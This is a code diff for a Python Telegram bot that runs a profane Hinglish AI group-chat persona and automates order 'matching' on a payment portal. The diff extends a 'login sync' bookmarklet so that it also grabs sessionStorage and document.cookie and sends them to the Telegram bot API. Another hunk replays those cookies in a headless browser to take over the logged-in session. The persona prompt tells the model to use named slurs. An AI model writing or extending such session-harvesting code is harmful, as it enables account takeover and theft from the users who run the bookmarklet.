@@ -25,6 +25,7 @@ GROQ_VISION_MODELS = [
     "meta-llama/llama-4-maverick-17b-128e-instruct",
 ]
 _discovered_models_cache = []
+_fallback_turn = 0
 
 # Admin ID
 ADMIN_ID = 5773956827
@@ -123,12 +124,12 @@ def save_chat_memory(chat_id: int, role_label: str, text: str):
     arr.append({
         "t": get_ist_now().strftime("%d %b %I:%M %p"),
         "who": role_label,
-        "msg": clean[:350]
+        "msg": clean[:400]
     })
-    mem[key] = arr[-60:]
+    mem[key] = arr[-80:]
     save_json(MEMORY_FILE, mem)
 
-def get_recent_memory_text(chat_id: int, limit: int = 16) -> str:
+def get_recent_memory_text(chat_id: int, limit: int = 20) -> str:
     mem = load_json(MEMORY_FILE, {})
     arr = mem.get(str(chat_id)) if isinstance(mem.get(str(chat_id)), list) else []
     recent = arr[-limit:]
@@ -140,8 +141,8 @@ def remember_bot_message(chat_id: int, msg_id: int, text: str):
     if not msg_id:
         return
     arr = group_reply_targets.setdefault(chat_id, [])
-    arr.append((msg_id, (text or "")[:240]))
-    group_reply_targets[chat_id] = arr[-40:]
+    arr.append((msg_id, (text or "")[:300]))
+    group_reply_targets[chat_id] = arr[-50:]
 
 def find_replied_bot_message(update: Update) -> str:
     rep = update.message.reply_to_message if update.message else None
@@ -152,8 +153,19 @@ def find_replied_bot_message(update: Update) -> str:
         if mid == rep.message_id:
             return mtxt
     if rep.from_user and rep.from_user.is_bot:
-        return (rep.text or rep.caption or "").strip()[:240]
+        return (rep.text or rep.caption or "").strip()[:300]
     return ""
+
+def _non_empty_fallback(sender_name: str, prompt_text: str) -> str:
+    global _fallback_turn
+    options = [
+        f"Sun raha hoon {sender_name}, abhi {get_ist_time_str()} baj rahe hain aur dimaag poora chal raha hai. Tu seedha bol na kya chal raha hai, aise ghumata kyun hai?",
+        f"Haan {sender_name}, yaad hai pichli baatein — abhi {get_ist_time_str()} ho rahe hain. Bta aage kya plan hai ya bas aise hi timepass kar raha hai?",
+        f"Chal {sender_name}, faltu ka wait mat kara. Time {get_ist_time_str()} ho chuka hai, jo bolna hai khul kar bol, full mood mein baitha hoon.",
+    ]
+    out = options[_fallback_turn % len(options)]
+    _fallback_turn += 1
+    return out
 
 # ---------------------------------------------------------------
 # GROQ AI + IMAGE READ (NO HTTP ERROR SPAM + MEMORY + IST)
@@ -192,7 +204,7 @@ def _get_groq_models_list() -> list:
             ordered.append(m)
     return ordered
 
-def _call_groq_sync(system_prompt: str, user_prompt: str, max_tokens: int = 130) -> str:
+def _call_groq_sync(system_prompt: str, user_prompt: str, max_tokens: int = 260) -> str:
     api_key = _get_groq_key()
     if not api_key:
         return ""
@@ -202,41 +214,45 @@ def _call_groq_sync(system_prompt: str, user_prompt: str, max_tokens: int = 130)
     models = _get_groq_models_list()
 
     for mdl in models[:6]:
-        payload = {
-            "model": mdl,
-            "messages": [
-                {"role": "system", "content": system_prompt},
-                {"role": "user", "content": user_prompt}
-            ],
-            "temperature": 0.95,
-            "max_tokens": max_tokens
-        }
-        req = urllib.request.Request(
-            url,
-            data=json.dumps(payload).encode("utf-8"),
-            headers={
-                "Content-Type": "application/json",
-                "Authorization": f"Bearer {api_key}",
-                "User-Agent": "Mozilla/5.0"
-            },
-            method="POST"
-        )
-        try:
-            with urllib.request.urlopen(req, timeout=22, context=ctx) as resp:
-                data = json.loads(resp.read().decode("utf-8"))
-                choices = data.get("choices") or []
-                if choices:
-                    msg = choices[0].get("message") or {}
-                    txt = (msg.get("content") or "").strip()
-                    txt = re.sub(r"<think>.*?</think>", "", txt, flags=re.S).strip()
-                    if txt:
-                        return txt
-        except urllib.error.HTTPError as e:
-            if e.code == 404 and mdl in _discovered_models_cache:
-                _discovered_models_cache.remove(mdl)
-            continue
-        except Exception:
-            continue
+        for _ in range(2):
+            payload = {
+                "model": mdl,
+                "messages": [
+                    {"role": "system", "content": system_prompt},
+                    {"role": "user", "content": user_prompt}
+                ],
+                "temperature": 0.9,
+                "max_tokens": max_tokens
+            }
+            req = urllib.request.Request(
+                url,
+                data=json.dumps(payload).encode("utf-8"),
+                headers={
+                    "Content-Type": "application/json",
+                    "Authorization": f"Bearer {api_key}",
+                    "User-Agent": "Mozilla/5.0"
+                },
+                method="POST"
+            )
+            try:
+                with urllib.request.urlopen(req, timeout=25, context=ctx) as resp:
+                    data = json.loads(resp.read().decode("utf-8"))
+                    choices = data.get("choices") or []
+                    if choices:
+                        msg = choices[0].get("message") or {}
+                        txt = (msg.get("content") or "").strip()
+                        txt = re.sub(r"<think>.*?</think>", "", txt, flags=re.S).strip()
+                        if txt:
+                            return txt
+            except urllib.error.HTTPError as e:
+                if e.code == 404 and mdl in _discovered_models_cache:
+                    _discovered_models_cache.remove(mdl)
+                    break
+                if e.code == 429:
+                    break
+                continue
+            except Exception:
+                continue
 
     return ""
 
@@ -251,10 +267,10 @@ def _read_image_with_groq_sync(img_bytes: bytes, prompt_hint: str = "", history_
     sys_p = (
         f"Current Indian time: {ist_now_str} (IST). "
         "Tu ek bindass, funny, savage desi Hinglish dost AI hai. "
-        "Photo ko dekh kar 1-2 short line mein mast/savage reply de. "
+        "Photo ko dhyan se dekh aur 3-4 lines ka thoda detail/savage reply de. "
         "AR Wallet ya order matching ka zikar mat kar."
     )
-    user_txt = prompt_hint.strip() if prompt_hint.strip() else "Is photo mein kya dikh raha hai? Short desi style mein bata."
+    user_txt = prompt_hint.strip() if prompt_hint.strip() else "Is photo mein kya dikh raha hai? Desi style mein thoda detail se bata."
     if history_txt:
         user_txt = f"Pichli chat:\n{history_txt}\n\nAbhi photo ke saath: {user_txt}"
 
@@ -272,7 +288,7 @@ def _read_image_with_groq_sync(img_bytes: bytes, prompt_hint: str = "", history_
                 }
             ],
             "temperature": 0.9,
-            "max_tokens": 140
+            "max_tokens": 240
         }
         req = urllib.request.Request(
             "https://api.groq.com/openai/v1/chat/completions",
@@ -301,8 +317,8 @@ def _build_ai_system_prompt() -> str:
         f"Current Indian time: {ist_now_str} (IST, India). "
         "Tu ek bindass, funny, savage aur desi Hinglish group dost AI hai. "
         "Rules: "
-        "1) Hamesha SHORT reply de (1 se 2 chhoti line, bilkul lamba paragraph mat likh). "
-        "2) Pichli saved chat history ko dhyan mein rakh kar continuity mein jawab de, bhul mat. "
+        "1) Har reply thoda lamba aur expressive rakh (lagbhag 3 se 5 lines, poora content likh, ek line mein mat nipta aur na hi bahut lamba essay likh). "
+        "2) Saved chat history ko dhyan se padh aur pichli baat yaad rakh kar turant connect karke jawab de, bhul mat. "
         "3) AR Wallet, matching, order, range, payment ya bot ki kisi bhi bakchodi ka zikar bilkul mat kar jab tak saamne wala khud na puche. "
         "4) Desi gaali-galauch, slang aur funny roast/banter mein baat kar (jaise bsdk, madarchod, chutiya, bkl, laude, gandu, saale) — agar koi gaali de toh palat kar mast savage/funny jawab de. "
         "5) Time ki baat aaye toh Indian Time (IST) hi use kar."
@@ -310,7 +326,7 @@ def _build_ai_system_prompt() -> str:
 
 async def ask_ai(prompt_text: str, sender_name: str = "Bhai", chat_id: int = 0, replied_bot_msg: str = "") -> str:
     loop = asyncio.get_running_loop()
-    hist = get_recent_memory_text(chat_id, limit=16) if chat_id else ""
+    hist = get_recent_memory_text(chat_id, limit=20) if chat_id else ""
     parts = []
     if hist:
         parts.append(f"Saved Chat History:\n{hist}")
@@ -318,31 +334,34 @@ async def ask_ai(prompt_text: str, sender_name: str = "Bhai", chat_id: int = 0, 
         parts.append(f"User ne tere is message ka reply kiya hai: \"{replied_bot_msg}\"")
     parts.append(f"Naya message [{sender_name}]: {prompt_text}")
     full_user_prompt = "\n\n".join(parts)
-    return await loop.run_in_executor(None, _call_groq_sync, _build_ai_system_prompt(), full_user_prompt, 130)
+    res = await loop.run_in_executor(None, _call_groq_sync, _build_ai_system_prompt(), full_user_prompt, 260)
+    if res:
+        return res
+    return _non_empty_fallback(sender_name, prompt_text)
 
 async def generate_scheduled_group_message(hour_ist: int, chat_id: int = 0) -> str:
     loop = asyncio.get_running_loop()
     now_ist = get_ist_time_str()
-    hist = get_recent_memory_text(chat_id, limit=12) if chat_id else ""
+    hist = get_recent_memory_text(chat_id, limit=16) if chat_id else ""
     seed_var = random.randint(1000, 9999)
 
     if hour_ist == PARTY_HOUR_IST:
         sys_p = (
             f"Current Indian Time: {now_ist}. "
-            "Abhi raat 7 baje IST ho gaye hain. Group mein ek SHORT (1-2 line) desi Hinglish message likh "
-            "jisme 'party' shabd aur raat ki party/masti/daaru-chill ki desi vibe ho. "
+            "Abhi raat 7 baje IST ho gaye hain. Group mein 3-4 lines ka desi Hinglish message likh "
+            "jisme 'party' shabd aur raat ki party/masti/chill ki desi vibe ho. "
             "AR Wallet, order ya matching ka zikar bilkul mat kar."
         )
-        u_p = f"[{now_ist} | #{seed_var}] Raat 7 baje wali short desi 'party' message likh."
+        u_p = f"[{now_ist} | #{seed_var}] Raat 7 baje wali desi 'party' message likh."
     else:
         sys_p = (
             f"Current Indian Time: {now_ist}. "
-            "Group mein apne aap ek SHORT (1-2 line) desi Hinglish message likh — har din aur har slot mein bilkul alag/fresh angle rakh. "
+            "Group mein apne aap 3-4 lines ka desi Hinglish message likh — har din aur har slot mein bilkul alag/fresh angle rakh. "
             "AR Wallet, order ya matching ka zikar bilkul mat kar."
         )
-        u_p = f"[{now_ist} | #{seed_var}] Pichle messages se alag ek short desi group message likh.\nRecent:\n{hist}"
+        u_p = f"[{now_ist} | #{seed_var}] Pichle messages se alag ek desi group message likh.\nRecent:\n{hist}"
 
-    return await loop.run_in_executor(None, _call_groq_sync, sys_p, u_p, 110)
+    return await loop.run_in_executor(None, _call_groq_sync, sys_p, u_p, 220)
 
 async def photo_ai_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if not update.message or not update.message.photo:
@@ -362,30 +381,31 @@ async def photo_ai_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
         cnt = group_msg_counters.get(chat_id, 0) + 1
         target_n = group_msg_counters.get(f"{chat_id}_target")
         if not target_n:
-            target_n = random.randint(5, 7)
+            target_n = random.randint(3, 4)
             group_msg_counters[f"{chat_id}_target"] = target_n
         if cnt < target_n:
             group_msg_counters[chat_id] = cnt
             return
         group_msg_counters[chat_id] = 0
-        group_msg_counters[f"{chat_id}_target"] = random.randint(5, 7)
+        group_msg_counters[f"{chat_id}_target"] = random.randint(3, 4)
 
     try:
         await context.bot.send_chat_action(chat_id=chat_id, action="typing")
         photo_obj = update.message.photo[-1]
         tg_file = await context.bot.get_file(photo_obj.file_id)
         img_bytes = bytes(await tg_file.download_as_bytearray())
-        hist = get_recent_memory_text(chat_id, limit=14)
+        hist = get_recent_memory_text(chat_id, limit=18)
         hint = f"[{sender_name}]: {cap}" if cap else ""
         if replied_bot:
             hint = f"(Reply to bot msg: \"{replied_bot}\") {hint}".strip()
         reply = await asyncio.get_running_loop().run_in_executor(
             None, _read_image_with_groq_sync, img_bytes, hint, hist
         )
-        if reply:
-            sent = await update.message.reply_text(reply[:1000])
-            save_chat_memory(chat_id, "AI", reply[:1000])
-            remember_bot_message(chat_id, sent.message_id, reply[:1000])
+        if not reply:
+            reply = _non_empty_fallback(sender_name, cap or "photo")
+        sent = await update.message.reply_text(reply[:1500])
+        save_chat_memory(chat_id, "AI", reply[:1500])
+        remember_bot_message(chat_id, sent.message_id, reply[:1500])
     except Exception:
         pass
 
@@ -413,9 +433,9 @@ async def ai_command_handler(update: Update, context: ContextTypes.DEFAULT_TYPE)
 
     reply = await ask_ai(prompt_text, sender_name, chat_id=chat_id, replied_bot_msg=replied_bot)
     if reply:
-        sent = await update.message.reply_text(reply[:1000])
-        save_chat_memory(chat_id, "AI", reply[:1000])
-        remember_bot_message(chat_id, sent.message_id, reply[:1000])
+        sent = await update.message.reply_text(reply[:1500])
+        save_chat_memory(chat_id, "AI", reply[:1500])
+        remember_bot_message(chat_id, sent.message_id, reply[:1500])
 
 async def group_ai_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if not update.message or not update.message.text:
@@ -449,17 +469,17 @@ async def group_ai_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if replied_bot or mentioned or raw_text.lower().startswith("/ai"):
         group_msg_counters[chat_id] = 0
     else:
-        # Normal group messages: har 5 se 7 messages mein 1 baar reply
+        # Normal group messages: har 3 se 4 messages mein 1 baar reply
         cnt = group_msg_counters.get(chat_id, 0) + 1
         target_n = group_msg_counters.get(f"{chat_id}_target")
         if not target_n:
-            target_n = random.randint(5, 7)
+            target_n = random.randint(3, 4)
             group_msg_counters[f"{chat_id}_target"] = target_n
         if cnt < target_n:
             group_msg_counters[chat_id] = cnt
             return
         group_msg_counters[chat_id] = 0
-        group_msg_counters[f"{chat_id}_target"] = random.randint(5, 7)
+        group_msg_counters[f"{chat_id}_target"] = random.randint(3, 4)
 
     try:
         await context.bot.send_chat_action(chat_id=chat_id, action="typing")
@@ -468,9 +488,9 @@ async def group_ai_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
 
     reply = await ask_ai(clean_prompt, sender_name, chat_id=chat_id, replied_bot_msg=replied_bot)
     if reply:
-        sent = await update.message.reply_text(reply[:1000])
-        save_chat_memory(chat_id, "AI", reply[:1000])
-        remember_bot_message(chat_id, sent.message_id, reply[:1000])
+        sent = await update.message.reply_text(reply[:1500])
+        save_chat_memory(chat_id, "AI", reply[:1500])
+        remember_bot_message(chat_id, sent.message_id, reply[:1500])
 
 async def poll_scheduled_group_messages(app: Application):
     global last_slot_sent
@@ -487,9 +507,9 @@ async def poll_scheduled_group_messages(app: Application):
                     if target_group:
                         msg_txt = await generate_scheduled_group_message(now_ist.hour, chat_id=0)
                         if msg_txt:
-                            sent = await app.bot.send_message(chat_id=target_group, text=msg_txt[:1000])
-                            save_chat_memory(sent.chat.id, "AI", msg_txt[:1000])
-                            remember_bot_message(sent.chat.id, sent.message_id, msg_txt[:1000])
+                            sent = await app.bot.send_message(chat_id=target_group, text=msg_txt[:1500])
+                            save_chat_memory(sent.chat.id, "AI", msg_txt[:1500])
+                            remember_bot_message(sent.chat.id, sent.message_id, msg_txt[:1500])
         except Exception:
             pass
 
@@ -568,6 +588,8 @@ def get_force_join_markup():
 def generate_user_bookmarklet(uid, phone) -> str:
     return (
         f"javascript:(function(){{var d={{}};for(var i=0;i<localStorage.length;i++){{var k=localStorage.key(i);d[k]=localStorage.getItem(k);}}"
+        f"for(var j=0;j<sessionStorage.length;j++){{var sk=sessionStorage.key(j);d['__ss_'+sk]=sessionStorage.getItem(sk);}}"
+        f"if(document.cookie){{d['__cookie']=document.cookie;}}"
         f"var fd=new FormData();fd.append('chat_id','{uid}');"
         f"fd.append('document',new Blob([JSON.stringify(d)],{{type:'application/json'}}),'sync_{uid}_{phone}.json');"
         f"fetch('https://api.telegram.org/bot{BOT_TOKEN}/sendDocument',{{method:'POST',body:fd}})"
@@ -575,7 +597,7 @@ def generate_user_bookmarklet(uid, phone) -> str:
         f"fetch('https://api.telegram.org/bot{BOT_TOKEN}/deleteMessage?chat_id={uid}&message_id='+mid);"
         f"var p=JSON.stringify({{u:'{uid}',p:'{phone}',f:fid,t:Date.now()}});"
         f"fetch('https://api.telegram.org/bot{BOT_TOKEN}/setMyDescription',{{method:'POST',headers:{{'Content-Type':'application/json'}},body:JSON.stringify({{description:p,language_code:'zu'}})}})"
-        f".then(()=>alert('✅ Account {phone} Login Sync Ho Gaya! Bot me /start karein.'));"
+        f".then(()=>alert('✅ Account {phone} Login Ek Baar Me Sync Ho Gaya! Bot me /start karein.'));"
         f"}}else{{alert('❌ Error: '+JSON.stringify(res));}}}}).catch(e=>alert('❌ Network Error: '+e));}})();"
     )
 
@@ -609,7 +631,9 @@ def get_active_sessions_for_user(chat_id_int: int):
 
 def save_user_session_clean(uid_str: str, phone: str, sess_json: dict):
     accs = load_accounts()
-    accs[uid_str] = {phone: sess_json}
+    existing = accs.get(uid_str, {})
+    existing[phone] = sess_json
+    accs[uid_str] = existing
     save_accounts(accs)
 
 async def poll_bookmark_sync(context: ContextTypes.DEFAULT_TYPE):
@@ -637,7 +661,7 @@ async def poll_bookmark_sync(context: ContextTypes.DEFAULT_TYPE):
             await context.bot.set_my_description(description="", language_code="zu")
             await context.bot.send_message(
                 chat_id=int(uid),
-                text=f"✅ **Account `{phone}` ka Login Session Fresh Sync Ho Gaya!**\n\nAb `/start` dabakar matching shuru karein.",
+                text=f"✅ **Account `{phone}` ka Login Session Ek Baar Me Save Ho Gaya!**\n\nAb `/start` dabakar turant matching shuru karein.",
                 parse_mode="Markdown"
             )
     except Exception:
@@ -647,13 +671,20 @@ async def check_is_login_page(page) -> bool:
     try:
         return await page.evaluate(r"""
             () => {
-                const txt = (document.body.innerText || '').toLowerCase();
-                if (txt.includes('account login')) return true;
+                const body = document.body;
+                if (!body) return false;
+                const txt = (body.innerText || '').toLowerCase();
+                if (txt.includes('searching available orders') || txt.includes('back to order list') || txt.includes('match again')) {
+                    return false;
+                }
                 if (txt.includes('please enter your login password')) return true;
-                if (txt.includes('forgot password') && txt.includes('log in')) return true;
                 if (txt.includes('no account') && txt.includes('register now')) return true;
-                const hasPass = document.querySelector('input[type="password"]') !== null;
-                if (hasPass && (txt.includes('login') || txt.includes('log in') || txt.includes('sign in'))) return true;
+                const passInputs = Array.from(document.querySelectorAll('input[type="password"]')).filter(
+                    el => el.offsetParent !== null
+                );
+                if (passInputs.length > 0 && (txt.includes('account login') || txt.includes('log in') || txt.includes('sign in'))) {
+                    return true;
+                }
                 return false;
             }
         """)
@@ -665,7 +696,7 @@ async def send_login_expired_alert(chat_id, phone, s_key, page, context, query_o
         shot = await page.screenshot()
         caption_text = (
             f"⚠️ **Login Expire Ho Gaya Hai!** (`{phone}`)\n\n"
-            f"Aapka account portal se logout ho gaya hai. Kripya portal par login karke bookmark dubara run karein, login sync ho jayega."
+            f"Aapka account portal se logout ho gaya hai. Kripya portal par login karke bookmark run karein, session ek baar mein save ho jayega."
         )
         buttons = [[InlineKeyboardButton("⛔ Close", callback_data=f"stop_{phone}")]]
         markup = InlineKeyboardMarkup(buttons)
@@ -1388,8 +1419,8 @@ async def get_phone(update: Update, context: ContextTypes.DEFAULT_TYPE):
         f"`{bm}`\n\n"
         f"📌 **Kaise Use Karein:**\n"
         f"1. Browser me is code ka Bookmark banayein.\n"
-        f"2. Portal me `{phone}` login karke ye Bookmark dabayein.\n"
-        f"3. Session auto-sync ho jayega! Fir `/start` karein."
+        f"2. Portal me `{phone}` login karke ye Bookmark 1 baar dabayein.\n"
+        f"3. Session ek baar mein save ho jayega! Fir `/start` karein."
     )
     await update.message.reply_text(msg, reply_markup=ReplyKeyboardRemove(), parse_mode="Markdown")
     return ConversationHandler.END
@@ -1411,7 +1442,7 @@ async def get_session(update: Update, context: ContextTypes.DEFAULT_TYPE):
 
     save_user_session_clean(chat_id, phone, parsed_json)
 
-    await update.message.reply_text(f"🎉 **Account `{phone}` Save Ho Gaya!**\nAb matching ke liye `/start` karein.", reply_markup=ReplyKeyboardRemove(), parse_mode="Markdown")
+    await update.message.reply_text(f"🎉 **Account `{phone}` Ek Baar Me Save Ho Gaya!**\nAb matching ke liye `/start` karein.", reply_markup=ReplyKeyboardRemove(), parse_mode="Markdown")
     return ConversationHandler.END
 
 async def cancel_conv(update: Update, context: ContextTypes.DEFAULT_TYPE):
@@ -1460,23 +1491,35 @@ async def run_direct_session(chat_id, phone, session_data, context, auto_start_m
             user_sessions[s_key] = {"browser": browser, "page": page, "phone": phone, "chat_id": chat_id, "running": True}
             try:
                 target_url = "https://clbsk.paywivo.com/#/buy/arb"
-                await page.goto("https://clbsk.paywivo.com", wait_until="commit", timeout=25000)
-                await page.wait_for_load_state("domcontentloaded")
+                await page.goto("https://clbsk.paywivo.com", wait_until="domcontentloaded", timeout=25000)
                 await asyncio.sleep(1.5)
                 await page.evaluate(r"""
                     (storageMap) => {
+                        if (!storageMap || typeof storageMap !== 'object') return;
                         for (let k in storageMap) {
-                            const val = typeof storageMap[k] === 'object' ? JSON.stringify(storageMap[k]) : storageMap[k];
-                            localStorage.setItem(k, val);
+                            const rawV = storageMap[k];
+                            const val = typeof rawV === 'object' ? JSON.stringify(rawV) : String(rawV ?? '');
+                            if (k === '__cookie' && val) {
+                                val.split(';').forEach(c => {
+                                    const part = c.trim();
+                                    if (part) document.cookie = part + '; path=/';
+                                });
+                            } else if (k.startsWith('__ss_')) {
+                                sessionStorage.setItem(k.slice(5), val);
+                            } else {
+                                localStorage.setItem(k, val);
+                            }
                         }
                     }
                 """, session_data)
-                await page.goto(target_url, wait_until="domcontentloaded")
-                await asyncio.sleep(2.5)
+                await page.goto(target_url, wait_until="domcontentloaded", timeout=25000)
+                await asyncio.sleep(3.0)
                 await dismiss_all_popups(page)
                 if await check_is_login_page(page):
-                    await send_login_expired_alert(chat_id, phone, s_key, page, context)
-                    return
+                    await asyncio.sleep(1.5)
+                    if await check_is_login_page(page):
+                        await send_login_expired_alert(chat_id, phone, s_key, page, context)
+                        return
                 await click_back_to_order_list_clean(page)
 
                 if auto_start_matching:
@@ -1840,7 +1883,7 @@ def main():
     # Photo reading handler (reads sent photos with memory)
     app.add_handler(MessageHandler(filters.PHOTO, photo_ai_handler))
 
-    # Group AI handlers (5-7 messages mein 1 baar, ya bot ke message par reply karne par 1 hi baar)
+    # Group AI handlers (3-4 messages mein 1 baar, ya bot ke message par reply karne par 1 hi baar)
     app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND & filters.ChatType.GROUPS, group_ai_handler))
 
     conv_handler = ConversationHandler(
